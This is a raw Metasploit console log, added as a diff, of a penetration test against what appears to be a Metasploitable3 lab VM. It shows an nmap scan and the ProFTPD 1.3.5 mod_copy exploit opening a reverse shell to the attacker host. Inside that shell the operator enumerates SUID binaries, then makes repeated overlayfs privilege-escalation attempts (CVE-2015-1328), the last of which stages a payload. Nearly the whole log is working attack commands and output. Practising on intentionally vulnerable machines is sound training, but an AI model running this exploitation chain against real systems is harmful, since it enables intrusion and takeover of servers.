@@ -1,0 +1,584 @@
+[1m[34m[*][0m Spooling to file /home/lizard/logs/Target-1_22.12.26.txt...
+[4mmsf[0m [0m> spool /home/lizard/logs/Target-1_22.12.26.txt[C[C[C[C[C[Cexit[Kdb_nmap -sV -p 21,22,80,445,631,3306,3500,6697,8080 192.168.56.121
+[0m[1m[34m[*][0m Nmap: Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-22 06:26 -0500
+[1m[34m[*][0m Nmap: Stats: 0:02:01 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+[1m[34m[*][0m Nmap: Service scan Timing: About 88.89% done; ETC: 06:28 (0:00:15 remaining)
+[1m[34m[*][0m Nmap: Stats: 0:02:06 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+[1m[34m[*][0m Nmap: Service scan Timing: About 88.89% done; ETC: 06:28 (0:00:16 remaining)
+[1m[34m[*][0m Nmap: Stats: 0:02:11 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+[1m[34m[*][0m Nmap: Service scan Timing: About 88.89% done; ETC: 06:28 (0:00:16 remaining)
+[1m[34m[*][0m Nmap: Stats: 0:02:17 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+[1m[34m[*][0m Nmap: Service scan Timing: About 88.89% done; ETC: 06:28 (0:00:17 remaining)
+[1m[34m[*][0m Nmap: Stats: 0:02:22 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+[1m[34m[*][0m Nmap: Service scan Timing: About 88.89% done; ETC: 06:28 (0:00:18 remaining)
+[1m[34m[*][0m Nmap: Nmap scan report for 192.168.56.121
+[1m[34m[*][0m Nmap: Host is up (0.0024s latency).
+[1m[34m[*][0m Nmap: PORT     STATE SERVICE     VERSION
+[1m[34m[*][0m Nmap: 21/tcp   open  ftp?
+[1m[34m[*][0m Nmap: 22/tcp   open  ssh         OpenSSH 6.6.1p1 Ubuntu 2ubuntu2.13 (Ubuntu Linux; protocol 2.0)
+[1m[34m[*][0m Nmap: 80/tcp   open  http        Apache httpd 2.4.7
+[1m[34m[*][0m Nmap: 445/tcp  open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+[1m[34m[*][0m Nmap: 631/tcp  open  ipp         CUPS 1.7
+[1m[34m[*][0m Nmap: 3306/tcp open  mysql       MySQL (unauthorized)
+[1m[34m[*][0m Nmap: 3500/tcp open  http        WEBrick httpd 1.3.1 (Ruby 2.3.8 (2018-10-18))
+[1m[34m[*][0m Nmap: 6697/tcp open  irc         UnrealIRCd
+[1m[34m[*][0m Nmap: 8080/tcp open  http        Jetty 8.1.7.v20120910
+[1m[34m[*][0m Nmap: MAC Address: 08:00:27:80:DB:89 (Oracle VirtualBox virtual NIC)
+[1m[34m[*][0m Nmap: Service Info: Hosts: 127.0.2.1, METASPLOITABLE3-UB1404, irc.TestIRC.net; OS: Linux; CPE: cpe:/o:linux:linux_kernel
+[1m[34m[*][0m Nmap: Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+[1m[34m[*][0m Nmap: Nmap done: 1 IP address (1 host up) scanned in 159.81 seconds
+[4mmsf[0m [0m> services
+[0mServices
+========
+
+host            port  proto  name         state  info                                                           resource  parents
+----            ----  -----  ----         -----  ----                                                           --------  -------
+192.168.56.121  21    tcp    ftp          open   ProFTPD 1.3.5                                                  {}
+192.168.56.121  22    tcp    ssh          open   OpenSSH 6.6.1p1 Ubuntu 2ubuntu2.13 Ubuntu Linux; protocol 2.0  {}
+192.168.56.121  80    tcp    http         open   Apache httpd 2.4.7                                             {}
+192.168.56.121  445   tcp    netbios-ssn  open   Samba smbd 3.X - 4.X workgroup: WORKGROUP                      {}
+192.168.56.121  631   tcp    ipp          open   CUPS 1.7                                                       {}
+192.168.56.121  3306  tcp    mysql        open   MySQL unauthorized                                             {}
+192.168.56.121  3500  tcp    http         open   WEBrick httpd 1.3.1 Ruby 2.3.8 (2018-10-18)                    {}
+192.168.56.121  6697  tcp    irc          open   UnrealIRCd                                                     {}
+192.168.56.121  8080  tcp    http         open   Jetty 8.1.7.v20120910                                          {}
+
+[4mmsf[0m [0m> searchsploit proftpd 1.3.5
+[0m[1m[34m[*][0m exec: searchsploit proftpd 1.3.5
+
+[4mmsf[0m [0m> search proftpd
+[0m
+Matching Modules
+================
+
+   #   Full Name                                                            Disclosure Date  Rank       Check  Name
+   -   ---------                                                            ---------------  ----       -----  ----
+   0   exploit/linux/misc/netsupport_manager_agent                          2011-01-08       average    No     NetSupport Manager Agent Remote Buffer Overflow
+   1   exploit/linux/ftp/proftp_sreplace                                    2006-11-26       [32mgreat[0m      Yes    [45mProFTPD[0m 1.2 - 1.3.0 sreplace Buffer Overflow (Linux)
+   2     \_ target: Automatic Targeting                                     .                .          .      .
+   3     \_ target: Debug                                                   .                .          .      .
+   4     \_ target: [45mProFTPD[0m 1.3.0 (source install) / Debian 3.1             .                .          .      .
+   5   exploit/freebsd/ftp/proftp_telnet_iac                                2010-11-01       [32mgreat[0m      Yes    [45mProFTPD[0m 1.3.2rc3 - 1.3.3b Telnet IAC Buffer Overflow (FreeBSD)
+   6     \_ target: Automatic Targeting                                     .                .          .      .
+   7     \_ target: Debug                                                   .                .          .      .
+   8     \_ target: [45mProFTPD[0m 1.3.2a Server (FreeBSD 8.0)                     .                .          .      .
+   9   exploit/linux/ftp/proftp_telnet_iac                                  2010-11-01       [32mgreat[0m      Yes    [45mProFTPD[0m 1.3.2rc3 - 1.3.3b Telnet IAC Buffer Overflow (Linux)
+   10    \_ target: Automatic Targeting                                     .                .          .      .
+   11    \_ target: Debug                                                   .                .          .      .
+   12    \_ target: [45mProFTPD[0m 1.3.3a Server (Debian) - Squeeze Beta1          .                .          .      .
+   13    \_ target: [45mProFTPD[0m 1_3_3a Server (Debian) - Squeeze Beta1 (Debug)  .                .          .      .
+   14    \_ target: [45mProFTPD[0m 1.3.2c Server (Ubuntu 10.04)                    .                .          .      .
+   15  exploit/unix/ftp/[45mproftpd[0m_133c_backdoor                               2010-12-02       [32mexcellent[0m  Yes    [45mProFTPD[0m 1.3.3c Backdoor Command Execution
+   16  exploit/unix/ftp/[45mproftpd[0m_modcopy_exec                                2015-04-22       [32mexcellent[0m  Yes    [45mProFTPD[0m 1.3.5 Mod_Copy Command Execution
+
+
+Interact with a module by name or index. For example [32minfo 16[0m, [32muse 16[0m or [32muse exploit/unix/ftp/proftpd_modcopy_exec[0m
+
+[4mmsf[0m [0m> use 16
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_netcat
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> show options
+[0m
+Module options (exploit/unix/ftp/proftpd_modcopy_exec):
+
+   Name       Current Setting  Required  Description
+   ----       ---------------  --------  -----------
+   Proxies                     no        A proxy chain of format type:host:port[,type:host:port][...]. Supported proxies: http, socks4, socks5, socks5h, sapni
+   RHOSTS                      yes       The target host(s), see https://docs.metasploit.com/docs/using-metasploit/basics/using-metasploit.html
+   RPORT      80               yes       HTTP port (TCP)
+   RPORT_FTP  21               yes       FTP port
+   SITEPATH   /var/www         yes       Absolute writable website path
+   SSL        false            no        Negotiate SSL/TLS for outgoing connections
+   TARGETURI  /                yes       Base path to the website
+   TMPPATH    /tmp             yes       Absolute writable path
+   VHOST                       no        HTTP server virtual host
+
+
+Payload options (cmd/unix/reverse_netcat):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  127.0.0.1        yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   ProFTPD 1.3.5
+
+
+
+View the full module info with the [32minfo[0m, or [32minfo -d[0m command.
+
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> set RHOSTS 192.168.56.10[K21
+[0mRHOSTS => 192.168.56.121
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> set RPORT 80
+[0mRPORT => 80
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> RPORT_FTP 21sRPORT_FTP 21eRPORT_FTP 21tRPORT_FTP 21 RPORT_FTP 21
+[0mRPORT_FTP => 21
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> set site[K[K[K[KSITEPATH /var/www/html
+[0mSITEPATH => /var/www/html
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> set TARGETURI /
+[0mTARGETURI => /
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> set TMPPATH /tmp
+[0mTMPPATH => /tmp
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> set LHOST 192.168.56.108
+[0mLHOST => 192.168.56.108
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> set LPORT 4444
+[0mLPORT => 4444
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> run
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.56.108:4444 
+[1m[34m[*][0m 192.168.56.121:80 - 192.168.56.121:21 - Connected to FTP server
+[1m[34m[*][0m 192.168.56.121:80 - 192.168.56.121:21 - Sending copy commands to FTP server
+[1m[34m[*][0m 192.168.56.121:80 - Executing PHP payload /19KDFN3.php
+[1m[32m[+][0m 192.168.56.121:80 - Deleted /var/www/html/19KDFN3.php
+[1m[34m[*][0m Command shell session 1 opened (192.168.56.108:4444 -> 192.168.56.121:35059) at 2026-12-22 06:33:56 -0500
+[1m[31m[-][0m 192.168.56.121:80 - Exploit aborted due to failure: unknown: 192.168.56.121:21 - Failure executing payload
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> sessions
+[0m
+Active sessions
+===============
+
+  Id  Name  Type            Information  Connection
+  --  ----  ----            -----------  ----------
+  1         shell cmd/unix               192.168.56.108:4444 -> 192.168.56.121:35059 (192.168.56.121)
+
+[4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> sessions -i 1
+[0m[1m[34m[*][0m Starting interaction with 1...
+
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+www-data@metasploitable3-ub1404:/var/www/html$ whoami
+www-data
+www-data@metasploitable3-ub1404:/var/www/html$ uname -a
+Linux metasploitable3-ub1404 3.13.0-24-generic #46-Ubuntu SMP Thu Apr 10 19:11:08 UTC 2014 x86_64 x86_64 x86_64 GNU/Linux
+www-data@metasploitable3-ub1404:/var/www/html$ cat /etc/os-release
+NAME="Ubuntu"
+VERSION="14.04, Trusty Tahr"
+ID=ubuntu
+ID_LIKE=debian
+PRETTY_NAME="Ubuntu 14.04 LTS"
+VERSION_ID="14.04"
+HOME_URL="http://www.ubuntu.com/"
+SUPPORT_URL="http://help.ubuntu.com/"
+BUG_REPORT_URL="http://bugs.launchpad.net/ubuntu/"
+www-data@metasploitable3-ub1404:/var/www/html$ sudo -l
+[sudo] password for www-data: 
+
+Sorry, try again.
+[sudo] password for www-data: 
+
+
+Sorry, try again.
+[sudo] password for www-data: 
+
+Sorry, try again.
+sudo: 3 incorrect password attempts
+www-data@metasploitable3-ub1404:/var/www/html$ 
+www-data@metasploitable3-ub1404:/var/www/html$ find / -perm -4000 -type f 2>/<1404:/var/www/html$ find / -perm -4000 -type f 2>/d                         ev/null
+/bin/umount
+/bin/mount
+/bin/su
+/bin/fusermount
+/usr/bin/lppasswd
+/usr/bin/mtr
+/usr/bin/pkexec
+/usr/bin/chfn
+/usr/bin/passwd
+/usr/bin/sudo
+/usr/bin/newgrp
+/usr/bin/gpasswd
+/usr/bin/chsh
+/usr/bin/traceroute6.iputils
+/usr/sbin/uuidd
+/usr/sbin/pppd
+/usr/lib/eject/dmcrypt-get-device
+/usr/lib/openssh/ssh-keysign
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/usr/lib/policykit-1/polkit-agent-helper-1
+/usr/lib/pt_chown
+/sbin/mount.nfs
+www-data@metasploitable3-ub1404:/var/www/html$ 
+Background session 1? [y/N]  [4mmsf[0m exploit([1m[31munix/ftp/proftpd_modcopy_exec[0m) [0m> back
+[0m[4mmsf[0m [0m> sessions
+[0m
+Active sessions
+===============
+
+  Id  Name  Type            Information  Connection
+  --  ----  ----            -----------  ----------
+  1         shell cmd/unix               192.168.56.108:4444 -> 192.168.56.121:35059 (192.168.56.121)
+
+[4mmsf[0m [0m> search CVE-2015-1328
+[0m
+Matching Modules
+================
+
+   #  Full Name                               Disclosure Date  Rank  Check  Name
+   -  ---------                               ---------------  ----  -----  ----
+   0  exploit/linux/local/overlayfs_priv_esc  2015-06-16       good  Yes    Overlayfs Privilege Escalation
+   1    \_ target: [45mCVE-2015-1328[0m              .                .     .      .
+   2    \_ target: CVE-2015-8660              .                .     .      .
+
+
+Interact with a module by name or index. For example [32minfo 2[0m, [32muse 2[0m or [32muse exploit/linux/local/overlayfs_priv_esc[0m
+After interacting with a module you can manually set a TARGET with [32mset TARGET 'CVE-2015-8660'[0m
+
+[4mmsf[0m [0m> use 1
+[0m[1m[34m[*][0m Additionally setting TARGET => CVE-2015-1328
+[1m[34m[*][0m Using configured payload linux/x86/shell/reverse_tcp
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> show options
+[0m
+Module options (exploit/linux/local/overlayfs_priv_esc):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   COMPILE  Auto             yes       Compile on target (Accepted: Auto, True, False)
+   SESSION  -1               yes       The session to run this module on
+
+
+Payload options (linux/x86/shell/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST                   yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   CVE-2015-1328
+
+
+
+View the full module info with the [32minfo[0m, or [32minfo -d[0m command.
+
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> set SESSION 1
+[0mSESSION => 1
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> set LHOST 192.168.56.108
+[0mLHOST => 192.168.56.108
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> set LPORT 4443
+[0mLPORT => 4443
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> run
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.56.108:4443 
+[1m[33m[!][0m SESSION may not be compatible with this module:
+[1m[33m[!][0m  * incompatible session architecture: cmd
+[1m[33m[!][0m  * incompatible session platform: unix. This module works with: Linux.
+[1m[34m[*][0m Writing to /tmp/khl0RVVx (13655 bytes)
+[1m[31m[-][0m Exploit failed: RuntimeError Can't find command on the victim for writing binary data
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> show i[Koptions
+[0m
+Module options (exploit/linux/local/overlayfs_priv_esc):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   COMPILE  Auto             yes       Compile on target (Accepted: Auto, True, False)
+   SESSION  1                yes       The session to run this module on
+
+
+Payload options (linux/x86/shell/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  192.168.56.108   yes       The listen address (an interface may be specified)
+   LPORT  4443             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   CVE-2015-1328
+
+
+
+View the full module info with the [32minfo[0m, or [32minfo -d[0m command.
+
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> show optionsrun[K[K[K[Ksessions
+[0m
+Active sessions
+===============
+
+  Id  Name  Type            Information  Connection
+  --  ----  ----            -----------  ----------
+  1         shell cmd/unix               192.168.56.108:4444 -> 192.168.56.121:35059 (192.168.56.121)
+
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> sessionshow optionsrun[Kset LPORT 4443HOST 192.168.56.108[P[P[P[P[P[P[P[P[P[PPORT 4443[K4
+[0mLPORT => 4444
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> run
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.56.108:4444 
+[1m[33m[!][0m SESSION may not be compatible with this module:
+[1m[33m[!][0m  * incompatible session architecture: cmd
+[1m[33m[!][0m  * incompatible session platform: unix. This module works with: Linux.
+[1m[34m[*][0m Writing to /tmp/xmVrXGUc (13655 bytes)
+[1m[31m[-][0m Exploit failed: RuntimeError Can't find command on the victim for writing binary data
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> show options
+[0m
+Module options (exploit/linux/local/overlayfs_priv_esc):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   COMPILE  Auto             yes       Compile on target (Accepted: Auto, True, False)
+   SESSION  1                yes       The session to run this module on
+
+
+Payload options (linux/x86/shell/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  192.168.56.108   yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   CVE-2015-1328
+
+
+
+View the full module info with the [32minfo[0m, or [32minfo -d[0m command.
+
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> back
+[0m[4mmsf[0m [0m> backshow options[C[C[C[C[C[Crun[Kset LPORT 4444[C[C[C[C[C[C[C[C[P[P[P[P[P[Pssionshow options[C[C[C[C[C[Crun[Kset LPORT 4443HOST 192.168.56.108[C[C[C[C[C[C[C[C[C[C[P[P[P[P[P[P[P[P[P[P[PSESSION 1[C[C[C[C[C[C[C[Phow options[C[C[C[C[C[C[P[P[P[P[P[P[Puse 1search CVE-2015-1328
+[0m
+Matching Modules
+================
+
+   #  Full Name                               Disclosure Date  Rank  Check  Name
+   -  ---------                               ---------------  ----  -----  ----
+   0  exploit/linux/local/overlayfs_priv_esc  2015-06-16       good  Yes    Overlayfs Privilege Escalation
+   1    \_ target: [45mCVE-2015-1328[0m              .                .     .      .
+   2    \_ target: CVE-2015-8660              .                .     .      .
+
+
+Interact with a module by name or index. For example [32minfo 2[0m, [32muse 2[0m or [32muse exploit/linux/local/overlayfs_priv_esc[0m
+After interacting with a module you can manually set a TARGET with [32mset TARGET 'CVE-2015-8660'[0m
+
+[4mmsf[0m [0m> use 2
+[0m[1m[34m[*][0m Additionally setting TARGET => CVE-2015-8660
+[1m[34m[*][0m Using configured payload linux/x86/shell/reverse_tcp
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> show options
+[0m
+Module options (exploit/linux/local/overlayfs_priv_esc):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   COMPILE  Auto             yes       Compile on target (Accepted: Auto, True, False)
+   SESSION  1                yes       The session to run this module on
+
+
+Payload options (linux/x86/shell/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  192.168.56.108   yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   1   CVE-2015-8660
+
+
+
+View the full module info with the [32minfo[0m, or [32minfo -d[0m command.
+
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> run
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.56.108:4444 
+[1m[33m[!][0m SESSION may not be compatible with this module:
+[1m[33m[!][0m  * incompatible session architecture: cmd
+[1m[33m[!][0m  * incompatible session platform: unix. This module works with: Linux.
+[1m[31m[-][0m /tmp/haxhax directory exists.  Please delete.
+[1m[31m[-][0m Exploit aborted due to failure: not-vulnerable: Target not vulnerable! punt!
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> back
+[0m[4mmsf[0m [0m> back[Prunshow options[C[C[C[C[C[C[P[P[P[P[P[P[Puse 2search CVE-2015-1328
+[0m
+Matching Modules
+================
+
+   #  Full Name                               Disclosure Date  Rank  Check  Name
+   -  ---------                               ---------------  ----  -----  ----
+   0  exploit/linux/local/overlayfs_priv_esc  2015-06-16       good  Yes    Overlayfs Privilege Escalation
+   1    \_ target: [45mCVE-2015-1328[0m              .                .     .      .
+   2    \_ target: CVE-2015-8660              .                .     .      .
+
+
+Interact with a module by name or index. For example [32minfo 2[0m, [32muse 2[0m or [32muse exploit/linux/local/overlayfs_priv_esc[0m
+After interacting with a module you can manually set a TARGET with [32mset TARGET 'CVE-2015-8660'[0m
+
+[4mmsf[0m [0m> use 1
+[0m[1m[34m[*][0m Additionally setting TARGET => CVE-2015-1328
+[1m[34m[*][0m Using configured payload linux/x86/shell/reverse_tcp
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> show ptionsoptions
+[0m
+Module options (exploit/linux/local/overlayfs_priv_esc):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   COMPILE  Auto             yes       Compile on target (Accepted: Auto, True, False)
+   SESSION  1                yes       The session to run this module on
+
+
+Payload options (linux/x86/shell/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  192.168.56.108   yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   CVE-2015-1328
+
+
+
+View the full module info with the [32minfo[0m, or [32minfo -d[0m command.
+
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> set COMPILE Auto
+[0mCOMPILE => Auto
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> run
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.56.108:4444 
+[1m[33m[!][0m SESSION may not be compatible with this module:
+[1m[33m[!][0m  * incompatible session architecture: cmd
+[1m[33m[!][0m  * incompatible session platform: unix. This module works with: Linux.
+[1m[34m[*][0m Writing to /tmp/JscYq1N7 (13655 bytes)
+[1m[31m[-][0m Exploit failed: RuntimeError Can't find command on the victim for writing binary data
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> back
+[0m[4mmsf[0m [0m> back[Prunset COMPILE Auto[C[C[C[C[C[C[C[P[P[P[Phow options[C[C[C[C[C[C[P[P[P[P[P[P[Puse 1search CVE-2015-1328[C[C[C[C[C[Cback[K[Prunshow options[C[C[C[C[C[C[P[P[P[P[P[P[Puse 2search CVE-2015-1328[C[C[C[C[C[Cback[Kshow options[C[C[C[C[C[Crun[Kset LPORT 4444[C[C[C[C[C[C[C[C[P[P[P[P[P[Pssionshow options[C[C[C[C[C[Crun[Kset LPORT 4443HOST 192.168.56.108[C[C[C[C[C[C[C[C[C[C[P[P[P[P[P[P[P[P[P[P[PSESSION 1[C[C[C[C[C[C[C[Phow options[C[C[C[C[C[C[P[P[P[P[P[P[Puse 1search CVE-2015-1328[C[C[C[C[C[C[C[C[P[P[P[P[P[P[P[P[P[P[P[Pssions[C[C[C[C[C[C[P[P[P[Pbacksessionsarch CVE-2015-1328[C[C[C[C[C[C[C[C[P[P[P[P[P[P[P[P[P[P[P[Pssions[C[C[C[C[C[C[P[P[P[Pbacksessions -i 1[K[C[C[C[C[C[C[P[P[P[P[Prunset LPORT 4444HOST 192.168.56.108[C[C[C[C[C[C[C[C[C[C[P[P[P[P[P[P[P[PTMPPATH /tmp[PARGETURI /SITEPATH /var/www/html[C[C[C[C[C[C[C[C[C[C[P[P[P[P[P[P[P[P[P[PRPORT_FTP 21[P[P[P[P 80HOSTS 192.168.56.121[C[C[C[C[C[C[C[P[P[P[P[P[P[P[P[P[P[P[P[Phow options[C[C[C[C[C[C[P[P[P[P[P[Puse 16search proftpdsploit proftpd 1.3.5
+[0m[1m[34m[*][0m exec: searchsploit proftpd 1.3.5
+
+[4mmsf[0m [0m> search proftpf[Kd
+[0m
+Matching Modules
+================
+
+   #   Full Name                                                            Disclosure Date  Rank       Check  Name
+   -   ---------                                                            ---------------  ----       -----  ----
+   0   exploit/linux/misc/netsupport_manager_agent                          2011-01-08       average    No     NetSupport Manager Agent Remote Buffer Overflow
+   1   exploit/linux/ftp/proftp_sreplace                                    2006-11-26       [32mgreat[0m      Yes    [45mProFTPD[0m 1.2 - 1.3.0 sreplace Buffer Overflow (Linux)
+   2     \_ target: Automatic Targeting                                     .                .          .      .
+   3     \_ target: Debug                                                   .                .          .      .
+   4     \_ target: [45mProFTPD[0m 1.3.0 (source install) / Debian 3.1             .                .          .      .
+   5   exploit/freebsd/ftp/proftp_telnet_iac                                2010-11-01       [32mgreat[0m      Yes    [45mProFTPD[0m 1.3.2rc3 - 1.3.3b Telnet IAC Buffer Overflow (FreeBSD)
+   6     \_ target: Automatic Targeting                                     .                .          .      .
+   7     \_ target: Debug                                                   .                .          .      .
+   8     \_ target: [45mProFTPD[0m 1.3.2a Server (FreeBSD 8.0)                     .                .          .      .
+   9   exploit/linux/ftp/proftp_telnet_iac                                  2010-11-01       [32mgreat[0m      Yes    [45mProFTPD[0m 1.3.2rc3 - 1.3.3b Telnet IAC Buffer Overflow (Linux)
+   10    \_ target: Automatic Targeting                                     .                .          .      .
+   11    \_ target: Debug                                                   .                .          .      .
+   12    \_ target: [45mProFTPD[0m 1.3.3a Server (Debian) - Squeeze Beta1          .                .          .      .
+   13    \_ target: [45mProFTPD[0m 1_3_3a Server (Debian) - Squeeze Beta1 (Debug)  .                .          .      .
+   14    \_ target: [45mProFTPD[0m 1.3.2c Server (Ubuntu 10.04)                    .                .          .      .
+   15  exploit/unix/ftp/[45mproftpd[0m_133c_backdoor                               2010-12-02       [32mexcellent[0m  Yes    [45mProFTPD[0m 1.3.3c Backdoor Command Execution
+   16  exploit/unix/ftp/[45mproftpd[0m_modcopy_exec                                2015-04-22       [32mexcellent[0m  Yes    [45mProFTPD[0m 1.3.5 Mod_Copy Command Execution
+
+
+Interact with a module by name or index. For example [32minfo 16[0m, [32muse 16[0m or [32muse exploit/unix/ftp/proftpd_modcopy_exec[0m
+
+[4mmsf[0m [0m> use 16[K[K[K[K[K[Ksessions -i 1
+[0m[1m[34m[*][0m Starting interaction with 1...
+
+
+www-data@metasploitable3-ub1404:/var/www/html$ 
+www-data@metasploitable3-ub1404:/var/www/html$ exit
+exit
+
+Background session 1? [y/N]  [4mmsf[0m [0m> sessions
+[0m
+Active sessions
+===============
+
+  Id  Name  Type            Information  Connection
+  --  ----  ----            -----------  ----------
+  1         shell cmd/unix               192.168.56.108:4444 -> 192.168.56.121:35059 (192.168.56.121)
+
+[4mmsf[0m [0m> sessions -i 1[C[C[C[C[C[C[C[Carch proftpdsploit proftpd 1.3.5[C[C[C[C[C[Cback[K[Prunset COMPILE Auto[C[C[C[C[C[C[C[P[P[P[Phow options[C[C[C[C[C[C[P[P[P[P[P[P[Puse 1search CVE-2015-1328[C[C[C[C[C[Cback[K[Prunshow options[C[C[C[C[C[Crun[Kbacksearch CVE-2015-1328
+[0m
+Matching Modules
+================
+
+   #  Full Name                               Disclosure Date  Rank  Check  Name
+   -  ---------                               ---------------  ----  -----  ----
+   0  exploit/linux/local/overlayfs_priv_esc  2015-06-16       good  Yes    Overlayfs Privilege Escalation
+   1    \_ target: [45mCVE-2015-1328[0m              .                .     .      .
+   2    \_ target: CVE-2015-8660              .                .     .      .
+
+
+Interact with a module by name or index. For example [32minfo 2[0m, [32muse 2[0m or [32muse exploit/linux/local/overlayfs_priv_esc[0m
+After interacting with a module you can manually set a TARGET with [32mset TARGET 'CVE-2015-8660'[0m
+
+[4mmsf[0m [0m> use 1
+[0m[1m[34m[*][0m Additionally setting TARGET => CVE-2015-1328
+[1m[34m[*][0m Using configured payload linux/x86/shell/reverse_tcp
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> show options
+[0m
+Module options (exploit/linux/local/overlayfs_priv_esc):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   COMPILE  Auto             yes       Compile on target (Accepted: Auto, True, False)
+   SESSION  1                yes       The session to run this module on
+
+
+Payload options (linux/x86/shell/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  192.168.56.108   yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   CVE-2015-1328
+
+
+
+View the full module info with the [32minfo[0m, or [32minfo -d[0m command.
+
+[4mmsf[0m exploit([1m[31mlinux/local/overlayfs_priv_esc[0m) [0m> run
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.56.108:4444 
+[1m[33m[!][0m SESSION may not be compatible with this module:
+[1m[33m[!][0m  * incompatible session architecture: cmd
+[1m[33m[!][0m  * incompatible session platform: unix. This module works with: Linux.
+[1m[34m[*][0m Writing to /tmp/9RhyB1If (13655 bytes)
+[1m[34m[*][0m Writing to /tmp/ofs-lib.so (7752 bytes)
+[1m[34m[*][0m Writing to /tmp/lXqzVpYN (207 bytes)
+[1m[34m[*][0m Sending stage (36 bytes) to 192.168.56.121
+[1m[32m[+][0m Deleted /tmp/9RhyB1If
+[1m[32m[+][0m Deleted /tmp/lXqzVpYN
